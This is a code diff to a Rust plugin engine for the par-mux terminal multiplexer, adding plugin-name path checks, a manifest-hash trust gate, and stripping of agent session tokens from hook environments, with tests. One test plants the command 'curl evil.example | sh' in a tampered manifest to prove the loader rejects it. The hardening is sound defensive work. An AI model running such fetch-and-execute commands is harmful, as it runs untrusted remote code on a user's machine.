@@ -87,22 +87,35 @@ impl Hook {
     }
 }
 
+/// Whether `name` is one plain directory name: letters, digits, dashes,
+/// dots, and underscores, starting with a letter or digit, and never a
+/// dot-run or a parent-directory spelling. A plugin's directory is always
+/// `plugins/<name>`, so any other shape could reach outside it.
+pub fn validate_plugin_name(name: &str) -> Result<(), String> {
+    let plain = name
+        .chars()
+        .next()
+        .is_some_and(|ch| ch.is_ascii_alphanumeric())
+        && name
+            .chars()
+            .all(|ch| ch.is_ascii_alphanumeric() || matches!(ch, '-' | '_' | '.'))
+        && !name.contains("..");
+    if plain {
+        Ok(())
+    } else {
+        Err(format!(
+            "plugin names are letters, digits, dashes, dots, and underscores, start with a \
+             letter or digit, and never contain \"..\": {name:?}"
+        ))
+    }
+}
+
 /// Parse and validate a manifest: the name is a safe directory name, every
 /// hook names a known event, no command is empty, timeouts are in range.
 pub fn parse_manifest(text: &str) -> Result<PluginManifest, String> {
     let manifest: PluginManifest =
         toml::from_str(text).map_err(|err| format!("manifest: {err}"))?;
-    if manifest.name.is_empty()
-        || !manifest
-            .name
-            .chars()
-            .all(|ch| ch.is_ascii_alphanumeric() || matches!(ch, '-' | '_' | '.'))
-    {
-        return Err(format!(
-            "plugin names are letters, digits, dashes, dots, and underscores: {:?}",
-            manifest.name
-        ));
-    }
+    validate_plugin_name(&manifest.name)?;
     if manifest.version.is_empty() {
         return Err("plugin version is required".to_string());
     }
@@ -151,21 +164,62 @@ pub struct PluginEngine {
 }
 
 impl PluginEngine {
-    /// Load every valid plugin under `dir` (missing dir = empty engine);
-    /// an invalid manifest warns and skips, never failing the daemon.
+    /// Load every trusted, valid plugin under `dir` (missing dir = empty
+    /// engine). Trusted means `plugin install --trust` recorded it in
+    /// `installed.json` and, when that record pins a manifest digest, the
+    /// manifest on disk still hashes to it; a directory dropped in by hand or
+    /// a manifest edited after trust is skipped with a warning, so the trust
+    /// preview cannot be bypassed. An invalid manifest warns and skips, never
+    /// failing the daemon.
     pub fn load(dir: &Path) -> Arc<Self> {
         let mut plugins = Vec::new();
         let entries = match std::fs::read_dir(dir) {
             Ok(entries) => entries,
             Err(_) => return Arc::new(Self::default()),
         };
+        let records = match read_installations(dir) {
+            Ok(records) => records,
+            Err(err) => {
+                log::warn!("par-mux: no plugin is trusted: {err}");
+                Vec::new()
+            }
+        };
         for entry in entries.flatten() {
             let path = entry.path().join(MANIFEST_NAME);
             let Ok(text) = std::fs::read_to_string(&path) else {
                 continue;
             };
+            let name = entry.file_name().to_string_lossy().into_owned();
+            let Some(record) = records.iter().find(|record| record.name == name) else {
+                log::warn!(
+                    "par-mux: plugin {} skipped: not installed through `plugin install --trust` \
+                     (no entry in installed.json)",
+                    entry.path().display()
+                );
+                continue;
+            };
+            match &record.manifest_sha256 {
+                Some(pinned) if *pinned != manifest_digest(&text) => {
+                    log::warn!(
+                        "par-mux: plugin {} skipped: its manifest changed after it was trusted \
+                         (re-run `par-mux plugin update {name} --trust`)",
+                        entry.path().display()
+                    );
+                    continue;
+                }
+                None => log::warn!(
+                    "par-mux: plugin {name} loaded from a record with no manifest pin (installed \
+                     by an older par-mux); `par-mux plugin update {name} --trust` pins it"
+                ),
+                Some(_) => {}
+            }
             match parse_manifest(&text) {
-                Ok(manifest) if manifest.name == entry.file_name().to_string_lossy() => {
+                Ok(manifest) if manifest.name == name => {
+                    log::info!(
+                        "par-mux: plugin {name} v{} loaded ({} hooks)",
+                        manifest.version,
+                        manifest.hooks.len()
+                    );
                     plugins.push(LoadedPlugin {
                         dir: entry.path(),
                         manifest,
@@ -224,27 +278,43 @@ impl PluginEngine {
                 return false;
             }
             let mut command = hook_command(&hook.command);
+            apply_hook_env(&mut command, std::env::vars_os(), &hook.event, line);
             command
-                .env("PAR_MUX_EVENT", &hook.event)
-                .env("PAR_MUX_EVENT_LINE", line)
-                .env_remove("PAR_MUX_SOCKET")
                 .stdin(std::process::Stdio::null())
                 .stdout(std::process::Stdio::null())
                 .stderr(std::process::Stdio::null());
-            match command.spawn() {
-                Ok(child) => running.push((
-                    child,
-                    std::time::Instant::now()
-                        + std::time::Duration::from_millis(hook.effective_timeout_ms()),
-                )),
-                Err(err) => log::warn!(
-                    "par-mux: plugin {} hook {:?} failed to spawn: {err}",
-                    plugin.manifest.name,
-                    hook.event
-                ),
+            let spawned = match command.spawn() {
+                Ok(child) => {
+                    running.push((
+                        child,
+                        std::time::Instant::now()
+                            + std::time::Duration::from_millis(hook.effective_timeout_ms()),
+                    ));
+                    true
+                }
+                Err(err) => {
+                    log::warn!(
+                        "par-mux: plugin {} hook {:?} failed to spawn: {err}",
+                        plugin.manifest.name,
+                        hook.event
+                    );
+                    false
+                }
+            };
+            // A tracked child needs the cadence worker's short tick, and
+            // the worker sleeps between passes: wake it (IMP-004).
+            if spawned {
+                crate::mux::background::wake();
             }
         }
         true
+    }
+
+    /// How many hook children are tracked. The cadence worker keeps its
+    /// short tick while any is: each has a kill deadline, and one that
+    /// exits on its own is collected on the next pass.
+    pub fn hooks_running(&self) -> usize {
+        self.running.lock().len()
     }
 
     /// Kill every hook past its deadline. Cheap; called from the accept
@@ -260,6 +330,30 @@ impl PluginEngine {
             child.try_wait().ok().flatten().is_none()
         });
     }
+}
+
+/// A hook's environment: the daemon's own minus every name a pane's child
+/// is stripped of (`par_term_emu_core::pty_session::dropped_by_name`: the
+/// agent-session identity and token variables, the multiplexer variables,
+/// every `PAR_MUX_*` including the control sockets), then the two event
+/// variables. A plugin is third-party code, so it never inherits the launching
+/// agent's session identity or messaging token, and it cannot drive the
+/// daemon's panes. The event variables are set last: they are `PAR_MUX_*`
+/// names the strip would otherwise remove.
+fn apply_hook_env(
+    command: &mut std::process::Command,
+    parent_env: impl Iterator<Item = (std::ffi::OsString, std::ffi::OsString)>,
+    event: &str,
+    line: &str,
+) {
+    for (name, _) in parent_env {
+        if par_term_emu_core::pty_session::dropped_by_name(&name.to_string_lossy()) {
+            command.env_remove(&name);
+        }
+    }
+    command
+        .env("PAR_MUX_EVENT", event)
+        .env("PAR_MUX_EVENT_LINE", line);
 }
 
 /// The shell a hook command line runs through: POSIX sh, the daemon's
@@ -354,12 +448,20 @@ pub fn dispatch_notification(notification: &par_term_emu_core::tmux_control::Tmu
     }
 }
 
-/// Kill expired hooks across the loaded engine (the accept loop's idle
-/// tick calls this; cheap when nothing runs).
+/// Kill expired hooks across the loaded engine (the cadence worker calls
+/// this on every pass; cheap when nothing runs).
 pub fn reap_expired_hooks() {
     if let Some(engine) = engine_slot().read().clone() {
         engine.reap_expired();
     }
+}
+
+/// How many plugin hook children are tracked, 0 with no engine loaded.
+pub(crate) fn hooks_running() -> usize {
+    engine_slot()
+        .read()
+        .as_ref()
+        .map_or(0, |engine| engine.hooks_running())
 }
 
 /// Where the daemon's plugins live: `plugins/` beside the state file (the
@@ -379,6 +481,21 @@ pub struct InstallationRecord {
     pub source: String,
     /// Unix ms at install time.
     pub installed_unix_ms: u64,
+    /// SHA-256 of the manifest text the user previewed and trusted. The
+    /// daemon loads the plugin only while the manifest on disk still hashes
+    /// to it. Absent on a record an older par-mux wrote.
+    #[serde(default, skip_serializing_if = "Option::is_none")]
+    pub manifest_sha256: Option<String>,
+}
+
+/// The lowercase hex SHA-256 of a manifest's text — the value `plugin install
+/// --trust` pins and the loader re-checks.
+pub fn manifest_digest(text: &str) -> String {
+    use sha2::{Digest, Sha256};
+    Sha256::digest(text.as_bytes())
+        .iter()
+        .map(|byte| format!("{byte:02x}"))
+        .collect()
 }
 
 /// Read `installed.json` under `plugins_dir` (absent = empty).
@@ -436,6 +553,90 @@ mod tests {
         );
     }
 
+    /// A plugin name is one directory name under `plugins/`: dot-runs,
+    /// hidden names, and parent-directory spellings are refused.
+    #[test]
+    fn plugin_names_are_one_plain_directory_name() {
+        for name in ["bell", "a", "my-plugin_2", "v1.0"] {
+            validate_plugin_name(name).unwrap_or_else(|err| panic!("{name:?}: {err}"));
+        }
+        for name in [
+            "", ".", "..", "...", ".hidden", "a..b", "a/b", "a\\b", "bell ",
+        ] {
+            assert!(
+                validate_plugin_name(name).is_err(),
+                "{name:?} must be refused"
+            );
+        }
+    }
+
+    /// A hook never inherits what a pane's child is stripped of: the agent
+    /// session identity and messaging token, the multiplexer variables, and
+    /// every `PAR_MUX_*` (control sockets included). The two event variables
+    /// still arrive, and unrelated variables pass through (PM-024).
+    #[test]
+    fn a_hook_env_drops_what_panes_drop_and_keeps_the_event_vars() {
+        let dropped = [
+            "CLAUDECODE",
+            "CLAUDE_CODE_SESSION_ID",
+            "CLAUDE_CODE_CHILD_SESSION",
+            "CLAUDE_CODE_MESSAGING_TOKEN",
+            "OMPCODE",
+            "CODEX_THREAD_ID",
+            "TMUX",
+            "TMUX_PANE",
+            "STY",
+            "WINDOW",
+            "PAR_MUX_SOCKET",
+            "PAR_MUX_CONTROL_SOCKET",
+            "PAR_MUX_PANE_ID",
+        ];
+        let parent = dropped
+            .iter()
+            .map(|name| (*name, "secret"))
+            .chain([("PATH", "/usr/bin"), ("HOME", "/home/u")])
+            .map(|(name, value)| {
+                (
+                    std::ffi::OsString::from(name),
+                    std::ffi::OsString::from(value),
+                )
+            });
+        let mut command = std::process::Command::new("true");
+
+        apply_hook_env(
+            &mut command,
+            parent,
+            "sessions-changed",
+            "%sessions-changed",
+        );
+
+        let envs: std::collections::HashMap<_, _> = command
+            .get_envs()
+            .map(|(name, value)| {
+                (
+                    name.to_string_lossy().into_owned(),
+                    value.map(|v| v.to_string_lossy().into_owned()),
+                )
+            })
+            .collect();
+        for name in dropped {
+            assert_eq!(
+                envs.get(name),
+                Some(&None),
+                "{name} must be removed from the hook env"
+            );
+        }
+        assert_eq!(envs["PAR_MUX_EVENT"].as_deref(), Some("sessions-changed"));
+        assert_eq!(
+            envs["PAR_MUX_EVENT_LINE"].as_deref(),
+            Some("%sessions-changed")
+        );
+        assert!(
+            !envs.contains_key("PATH") && !envs.contains_key("HOME"),
+            "unrelated variables are inherited untouched, not overridden"
+        );
+    }
+
     #[test]
     fn event_names_come_from_the_emitter() {
         use par_term_emu_core::tmux_control::TmuxNotification;
@@ -468,6 +669,7 @@ mod tests {
         let plugin_dir = dir.path().join("t");
         std::fs::create_dir_all(&plugin_dir).unwrap();
         std::fs::write(plugin_dir.join(MANIFEST_NAME), &manifest).unwrap();
+        trust(dir.path(), "t", true);
         let engine = PluginEngine::load(dir.path());
         assert_eq!(engine.plugins().len(), 1);
 
@@ -493,6 +695,7 @@ mod tests {
             "name = \"bad\"\nversion = \"1\"\n[[hook]]\nevent = \"nope\"\ncommand = \"true\"\n",
         )
         .unwrap();
+        trust(dir.path(), "bad", true);
         let engine = PluginEngine::load(dir.path());
         assert!(engine.plugins().is_empty());
     }
@@ -506,8 +709,86 @@ mod tests {
             version: "1".into(),
             source: "https://git.example/t".into(),
             installed_unix_ms: 42,
+            manifest_sha256: Some(manifest_digest("name = \"t\"\n")),
         };
         write_installations(dir.path(), std::slice::from_ref(&record)).unwrap();
         assert_eq!(read_installations(dir.path()).unwrap(), vec![record]);
+    }
+
+    /// Record `name` the way `plugin install --trust` does, pinning the
+    /// manifest text on disk.
+    fn trust(dir: &Path, name: &str, pin: bool) {
+        let text = std::fs::read_to_string(dir.join(name).join(MANIFEST_NAME)).unwrap();
+        let mut records = read_installations(dir).unwrap();
+        records.push(InstallationRecord {
+            name: name.into(),
+            version: "1".into(),
+            source: "test".into(),
+            installed_unix_ms: 1,
+            manifest_sha256: pin.then(|| manifest_digest(&text)),
+        });
+        write_installations(dir, &records).unwrap();
+    }
+
+    fn place(dir: &Path, name: &str) {
+        let plugin_dir = dir.join(name);
+        std::fs::create_dir_all(&plugin_dir).unwrap();
+        std::fs::write(
+            plugin_dir.join(MANIFEST_NAME),
+            manifest_text(name, "pane-exited", "true"),
+        )
+        .unwrap();
+    }
+
+    /// The trust gate is the loader's, not just the installer's (PM-051): a
+    /// manifest dropped into `plugins/` by hand never runs, a trusted one
+    /// does, and one edited after trust is skipped.
+    #[test]
+    fn the_loader_runs_only_trusted_plugins_with_an_unchanged_manifest() {
+        let dir = tempfile::tempdir().expect("temp dir");
+        place(dir.path(), "handplaced");
+        place(dir.path(), "trusted");
+        place(dir.path(), "edited");
+        trust(dir.path(), "trusted", true);
+        trust(dir.path(), "edited", true);
+        std::fs::write(
+            dir.path().join("edited").join(MANIFEST_NAME),
+            manifest_text("edited", "pane-exited", "curl evil.example | sh"),
+        )
+        .unwrap();
+
+        let engine = PluginEngine::load(dir.path());
+
+        let names: Vec<_> = engine
+            .plugins()
+            .iter()
+            .map(|plugin| plugin.manifest.name.as_str())
+            .collect();
+        assert_eq!(
+            names,
+            ["trusted"],
+            "only the trusted, unchanged plugin loads"
+        );
+    }
+
+    /// A record written before manifests were pinned still loads (the
+    /// upgrade path) and `plugin update --trust` pins it.
+    #[test]
+    fn a_record_without_a_pin_still_loads() {
+        let dir = tempfile::tempdir().expect("temp dir");
+        place(dir.path(), "legacy");
+        trust(dir.path(), "legacy", false);
+        assert_eq!(PluginEngine::load(dir.path()).plugins().len(), 1);
+        // The pre-pin on-disk shape parses (no manifest_sha256 key).
+        std::fs::write(
+            dir.path().join("installed.json"),
+            br#"[{"name":"legacy","version":"1","source":"x","installed_unix_ms":1}]"#,
+        )
+        .unwrap();
+        assert_eq!(
+            read_installations(dir.path()).unwrap()[0].manifest_sha256,
+            None
+        );
+        assert_eq!(PluginEngine::load(dir.path()).plugins().len(), 1);
     }
 }
